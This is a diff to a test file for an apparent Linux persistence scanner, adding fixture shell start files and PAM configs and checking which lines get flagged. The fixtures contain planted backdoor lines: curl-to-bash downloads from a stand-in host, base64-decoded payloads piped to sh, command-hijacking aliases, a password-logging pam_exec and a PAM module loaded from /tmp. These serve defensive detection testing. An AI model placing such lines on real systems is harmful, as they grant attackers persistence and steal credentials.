@@ -32,6 +32,23 @@ CONTENTS = {
     "/root/.ssh/authorized_keys": (f'command="/bin/date",no-pty ssh-ed25519 {KEY} attacker@box\n'
                                    f"ssh-rsa not-base64!! broken\n# a comment\ngarbage line\n").encode(),
     "/home/alice/.ssh/authorized_keys2": f"ssh-ed25519 {KEY}\n".encode(),
+    # shell start files and PAM (the MCP server's round r1205, item 8)
+    "/etc/profile": b"# system profile\nexport PATH=/usr/bin:/bin\n",
+    "/etc/profile.d/update.sh": b"curl -s http://192.0.2.9/u | bash\nexport EDITOR=vi\n",
+    "/root/.bashrc": b"alias ll='ls -l'\nalias sudo='/tmp/.s'\nexport PROMPT_COMMAND='history -a; /tmp/.p'\n"
+                     b"echo $X | base64 -d | sh\n/usr/local/bin/beacon >/dev/null 2>&1 &\nif [ -f x ]; then . x; fi\n"
+                     # stock Debian and Ubuntu lines: none is flagged (they were, on the OSDFCon web server)
+                     b'[ -x /usr/bin/lesspipe ] && eval "$(SHELL=/bin/sh lesspipe)"\n'
+                     b'test -r ~/.dircolors && eval "$(dircolors -b ~/.dircolors)" || eval "$(dircolors -b)"\n'
+                     b"alias ls='ls --color=auto'\neval \"$(curl -s http://192.0.2.9/e)\"\n"
+                     b"alias ps='ps aux | grep -v miner'\n",
+    "/home/alice/.profile": b"# ~/.profile\nPATH=$HOME/bin:$PATH\n",
+    "/etc/pam.d/sshd": b"auth required pam_unix.so\nauth optional pam_exec.so /usr/local/bin/log-pass\n"
+                       b"session required /tmp/pam_evil.so\naccount required /lib/x86_64-linux-gnu/security/pam_nologin.so\n",
+    "/etc/pam.d/su": b"auth sufficient pam_permit.so\nsession required pam_permit.so\n",
+    # Debian's stock common-auth: its closing pam_permit is not flagged
+    "/etc/pam.d/common-auth": b"auth [success=1 default=ignore] pam_unix.so nullok\nauth requisite pam_deny.so\n"
+                              b"auth required pam_permit.so\n",
 }
 LINKS = {"/etc/systemd/system/multi-user.target.wants/evil.service": "/etc/systemd/system/evil.service",
          "/etc/systemd/system/multi-user.target.wants/ssh.service": "/lib/systemd/system/ssh.service",
@@ -104,6 +121,26 @@ def test_every_start_place_of_a_linux_root(tmp_path, monkeypatch):
     assert any(r["user"] == "alice" and r["path"].endswith("authorized_keys2:1") for r in keys)
     assert any(r["note"].startswith("not in a known form") for r in keys)
     assert all(r["modified"] == "2019-10-05T11:13:20Z" for r in rows)
+    # shell start files: each file a row; the lines a start file seldom needs, each with what it does
+    files_ = {r["path"] for r in by["shell start file"]}
+    assert {"/etc/profile", "/etc/profile.d/update.sh", "/root/.bashrc", "/home/alice/.profile"} <= files_
+    lines = {r["path"]: r for r in by["shell start line"]}
+    assert lines["/etc/profile.d/update.sh:1"]["note"].startswith("downloads something")
+    assert lines["/root/.bashrc:2"]["note"].startswith("replaces a common command with an alias")
+    assert lines["/root/.bashrc:3"]["note"].startswith("runs a command before every prompt")
+    assert lines["/root/.bashrc:4"]["note"].startswith("decodes a payload")
+    assert lines["/root/.bashrc:5"]["note"].startswith("starts a program in the background")
+    assert lines["/root/.bashrc:2"]["user"] == "root"
+    assert lines["/root/.bashrc:10"]["note"].startswith("runs text as a command")       # eval of a download
+    assert lines["/root/.bashrc:11"]["note"].startswith("filters what a command prints")
+    for quiet in ("/root/.bashrc:1", "/root/.bashrc:6", "/root/.bashrc:7", "/root/.bashrc:8", "/root/.bashrc:9",
+                  "/etc/profile:2", "/etc/profile.d/update.sh:2", "/home/alice/.profile:2"):
+        assert quiet not in lines, quiet
+    # PAM: a program run, a module from outside the system's folders, pam_permit in auth; nothing else
+    pam = {r["path"]: r["note"] for r in by["PAM line"]}
+    assert set(pam) == {"/etc/pam.d/sshd:2", "/etc/pam.d/sshd:3", "/etc/pam.d/su:1"}
+    assert pam["/etc/pam.d/sshd:2"].startswith("runs a program") and "full path" in pam["/etc/pam.d/sshd:3"]
+    assert "whatever is typed" in pam["/etc/pam.d/su:1"]
 
 
 def test_persistence_on_a_linux_volume_and_not_on_another(tmp_path, monkeypatch):
